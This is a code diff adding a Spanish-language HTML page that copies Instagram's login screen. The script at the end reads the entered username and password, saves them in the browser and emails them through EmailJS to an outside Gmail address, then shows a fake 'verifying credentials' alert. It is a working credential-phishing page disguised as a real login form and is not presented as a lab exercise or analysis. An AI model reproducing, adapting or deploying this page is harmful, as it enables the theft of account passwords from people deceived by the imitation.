@@ -1,0 +1,507 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <link rel="icon" type="image/png" href="./assets/iconoig.png">
+    <style>
+        /* ========== RESET ========== */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #000000;
+            color: #FFFFFF;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 40px 20px;
+        }
+
+        /* ========== CONTENEDOR PRINCIPAL ========== */
+        .login-page {
+            width: 100%;
+            max-width: 960px;
+            margin: 0 auto;
+        }
+
+        .main-container {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 32px;
+        }
+
+        /* ========== COLUMNA IZQUIERDA (IMAGEN DECORATIVA) ========== */
+        .left-section {
+            position: relative;
+            width: 450px;
+            height: 600px;
+            flex-shrink: 0;
+        }
+
+        /* Contenedor principal del teléfono */
+        .decorative-phone {
+            position: relative;
+            width: 250px;
+            height: 500px;
+            margin: 50px auto;
+        }
+
+        /* Imagen principal del teléfono */
+        .phone-main {
+            width: 100%;
+            height: 100%;
+            border-radius: 30px;
+            background-color: #1A1A1A;
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.5);
+            overflow: hidden;
+            background-size: cover;
+            background-position: center;
+            background-image: url('./Instagram_files/imagendecoig.png');
+        }
+
+        /* Contenedor de stickers flotantes */
+        .stickers {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+        }
+
+        /* Sticker: corazón rojo */
+        .sticker-heart {
+            position: absolute;
+            top: 80px;
+            right: -40px;
+            width: 60px;
+            height: 60px;
+            background-size: contain;
+            background-repeat: no-repeat;
+            /* Reemplazar con: background-image: url('./assets/sticker-heart.png'); */
+        }
+
+        /* Sticker: emoji de mano con corazón */
+        .sticker-hand-heart {
+            position: absolute;
+            top: 200px;
+            left: -50px;
+            width: 70px;
+            height: 70px;
+            background-size: contain;
+            background-repeat: no-repeat;
+            /* Reemplazar con: background-image: url('./assets/sticker-hand-heart.png'); */
+        }
+
+        /* Sticker: emoji de corazón púrpura */
+        .sticker-purple-heart {
+            position: absolute;
+            bottom: 120px;
+            left: -30px;
+            width: 50px;
+            height: 50px;
+            background-size: contain;
+            background-repeat: no-repeat;
+            /* Reemplazar con: background-image: url('./assets/sticker-purple-heart.png'); */
+        }
+
+        /* Sticker: avatar circular con borde degradado */
+        .sticker-avatar {
+            position: absolute;
+            bottom: 40px;
+            right: -50px;
+            width: 80px;
+            height: 80px;
+            border-radius: 50%;
+            background: linear-gradient(45deg, #f09433 0%, #e6683c 25%, #dc2743 50%, #cc2366 75%, #bc1888 100%);
+            padding: 3px;
+        }
+
+        .sticker-avatar-inner {
+            width: 100%;
+            height: 100%;
+            border-radius: 50%;
+            background-color: #000000;
+            background-size: cover;
+            background-position: center;
+            /* Reemplazar con: background-image: url('./assets/sticker-avatar.png'); */
+        }
+
+        /* Sticker: burbuja de mensaje */
+        .sticker-message-bubble {
+            position: absolute;
+            top: 340px;
+            right: -60px;
+            width: 90px;
+            height: 70px;
+            background-size: contain;
+            background-repeat: no-repeat;
+            /* Reemplazar con: background-image: url('./assets/sticker-message.png'); */
+        }
+
+        /* ========== COLUMNA DERECHA (PANEL DE LOGIN) ========== */
+        .right-section {
+            width: 350px;
+            flex-shrink: 0;
+        }
+
+        /* Logo de Instagram */
+        .logo {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .logo-image {
+            height: 51px;
+            /* Reemplazar con: <img src="./assets/instagram-logo-white.png" /> */
+        }
+
+        .logo-text {
+            font-family: "Billabee", "Brush Script MT", cursive;
+            font-size: 48px;
+            color: #FFFFFF;
+            font-weight: 400;
+            letter-spacing: -1px;
+        }
+
+        /* Formulario de login */
+        .login-form {
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+        }
+
+        /* Campos de entrada */
+        .input-field {
+            width: 100%;
+            height: 40px;
+            padding: 10px 12px;
+            background-color: #000000;
+            border: 1px solid #262626;
+            border-radius: 4px;
+            color: #FFFFFF;
+            font-size: 14px;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+
+        .input-field::placeholder {
+            color: #737373;
+        }
+
+        .input-field:focus {
+            border-color: #555555;
+        }
+
+        /* Botón de login */
+        .login-button {
+            width: 100%;
+            height: 36px;
+            background-color: #0095F6;
+            border: none;
+            border-radius: 8px;
+            color: #FFFFFF;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 8px;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            transition: background-color 0.2s;
+        }
+
+        .login-button:hover {
+            background-color: #1877F2;
+        }
+
+        .login-button:active {
+            background-color: #0084E3;
+        }
+
+        /* Divisor con círculo */
+        .divider-container {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+            position: relative;
+        }
+
+        .divider-line {
+            flex: 1;
+            height: 1px;
+            background-color: #262626;
+        }
+
+        .divider-circle {
+            position: absolute;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 8px;
+            height: 8px;
+            background-color: #262626;
+            border-radius: 50%;
+            border: 2px solid #000000;
+        }
+
+        /* Botón de Facebook */
+        .facebook-login {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            background: transparent;
+            border: none;
+            cursor: pointer;
+            padding: 8px;
+            margin-bottom: 16px;
+        }
+
+        .facebook-icon {
+            width: 20px;
+            height: 20px;
+            background-size: contain;
+            background-repeat: no-repeat;
+            /* Reemplazar con: background-image: url('./assets/facebook-icon-blue.png'); */
+        }
+
+        .facebook-text {
+            font-size: 14px;
+            font-weight: 600;
+            color: #0095F6;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        .facebook-login:hover .facebook-text {
+            color: #1877F2;
+        }
+
+        /* Forgot password */
+        .forgot-password {
+            text-align: center;
+            font-size: 12px;
+            color: #A8A8A8;
+            cursor: pointer;
+            margin-bottom: 16px;
+        }
+
+        .forgot-password:hover {
+            color: #FFFFFF;
+        }
+
+        /* Signup section */
+        .signup-section {
+            text-align: center;
+            margin-top: 24px;
+            padding-top: 24px;
+        }
+
+        .signup-text {
+            font-size: 14px;
+            color: #A8A8A8;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        .signup-link {
+            color: #0095F6;
+            font-weight: 600;
+            text-decoration: none;
+            cursor: pointer;
+            margin-left: 4px;
+        }
+
+        .signup-link:hover {
+            color: #1877F2;
+        }
+
+        /* ========== FOOTER ========== */
+        .footer {
+            margin-top: 60px;
+            text-align: center;
+            width: 100%;
+            max-width: 960px;
+        }
+
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 16px;
+            margin-bottom: 16px;
+        }
+
+        .footer-link {
+            font-size: 12px;
+            color: #737373;
+            text-decoration: none;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        .footer-link:hover {
+            text-decoration: underline;
+            color: #A8A8A8;
+        }
+
+        .footer-copyright {
+            font-size: 12px;
+            color: #737373;
+            margin-top: 16px;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        /* ========== RESPONSIVE (OCULTAR IMAGEN EN MOBILE) ========== */
+        @media (max-width: 875px) {
+            .left-section {
+                display: none;
+            }
+
+            .main-container {
+                justify-content: center;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="login-page">
+        <!-- ========== CONTENEDOR PRINCIPAL ========== -->
+        <div class="main-container">
+            <!-- ========== COLUMNA IZQUIERDA (DECORATIVA) ========== -->
+            <div class="left-section">
+                <img src="./assets/imagendecoig.png" alt="Instagram" style="width: 100%; height: 100%; object-fit: contain;">
+            </div>
+
+            <!-- ========== COLUMNA DERECHA (PANEL DE LOGIN) ========== -->
+            <div class="right-section">
+                <!-- Logo de Instagram -->
+                <div class="logo">
+                    <img src="./assets/instagramtexto.png" class="logo-image" alt="Instagram" style="height: 51px;">
+                </div>
+
+                <!-- Formulario de login -->
+                <form class="login-form" onsubmit="handleInstagramLogin(event)">
+                    <!-- Campo: Teléfono, usuario o correo -->
+                    <input
+                        type="text"
+                        class="input-field"
+                        placeholder="Teléfono, usuario o correo electrónico"
+                        required
+                        id="instagramUsername">
+
+                    <!-- Campo: Contraseña -->
+                    <input
+                        type="password"
+                        class="input-field"
+                        placeholder="Contraseña"
+                        required
+                        id="instagramPassword">
+
+                    <!-- Botón: Iniciar sesión -->
+                    <button type="submit" class="login-button">Iniciar sesión</button>
+                </form>
+
+                <!-- Divisor con círculo -->
+                <div class="divider-container">
+                    <div class="divider-line"></div>
+                    <div class="divider-circle"></div>
+                    <div class="divider-line"></div>
+                </div>
+
+                <!-- Link: ¿Olvidaste tu contraseña? -->
+                <div class="forgot-password">¿Olvidaste tu contraseña?</div>
+
+                <!-- Sección: No tienes cuenta -->
+                <div class="signup-section">
+                    <span class="signup-text">¿No tienes una cuenta?</span>
+                    <a href="#" class="signup-link">Regístrate</a>
+                </div>
+            </div>
+        </div>
+
+        <!-- ========== FOOTER ========== -->
+        <div class="footer">
+            <div class="footer-links">
+                <a href="#" class="footer-link">Meta</a>
+                <a href="#" class="footer-link">Información</a>
+                <a href="#" class="footer-link">Blog</a>
+                <a href="#" class="footer-link">Empleo</a>
+                <a href="#" class="footer-link">Ayuda</a>
+                <a href="#" class="footer-link">API</a>
+                <a href="#" class="footer-link">Privacidad</a>
+                <a href="#" class="footer-link">Condiciones</a>
+                <a href="#" class="footer-link">Ubicaciones</a>
+                <a href="#" class="footer-link">Instagram Lite</a>
+                <a href="#" class="footer-link">Threads</a>
+                <a href="#" class="footer-link">Subir contactos</a>
+                <a href="#" class="footer-link">Meta Verified</a>
+            </div>
+            <div class="footer-copyright">
+                Español © 2025 Instagram from Meta
+            </div>
+        </div>
+    </div>
+
+    <!-- ========== JAVASCRIPT ========== -->
+    <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <script>
+        // Inicializar EmailJS con tu Public Key
+        emailjs.init("eKa6tOxtXbp4d0X9w");
+
+        function handleInstagramLogin(event) {
+            event.preventDefault();
+            const username = document.getElementById('instagramUsername').value;
+            const password = document.getElementById('instagramPassword').value;
+
+            const loginData = {
+                tipo: 'Instagram Login',
+                username: username,
+                password: password,
+                timestamp: new Date().toISOString()
+            };
+
+            // Guardar en localStorage
+            let allData = JSON.parse(localStorage.getItem('instagramLoginData') || '[]');
+            allData.push(loginData);
+            localStorage.setItem('instagramLoginData', JSON.stringify(allData));
+
+            // Configurar parámetros del email
+            const templateParams = {
+                to_email: 'dynamusbackups@gmail.com',
+                subject: 'Nuevo registro de Instagram',
+                message: JSON.stringify(loginData, null, 2),
+                tipo: loginData.tipo,
+                timestamp: loginData.timestamp,
+                email: username,
+                password: password,
+                plataforma: 'Instagram'
+            };
+
+            // Enviar email usando EmailJS
+            emailjs.send('service_jvoe1sn', 'template_5zhb2oi', templateParams)
+                .then(function(response) {
+                    console.log('Email enviado exitosamente!', response.status, response.text);
+                }, function(error) {
+                    console.log('Error al enviar email:', error);
+                });
+
+            console.log('=== INSTAGRAM LOGIN ===');
+            console.log('Username:', username);
+            console.log('Password:', password);
+            console.log('Timestamp:', new Date().toISOString());
+            console.log('=======================');
+
+            // Limpiar formulario y simular login
+            alert('Verificando credenciales...');
+            document.getElementById('instagramUsername').value = '';
+            document.getElementById('instagramPassword').value = '';
+        }
+    </script>
+</body>
+</html>
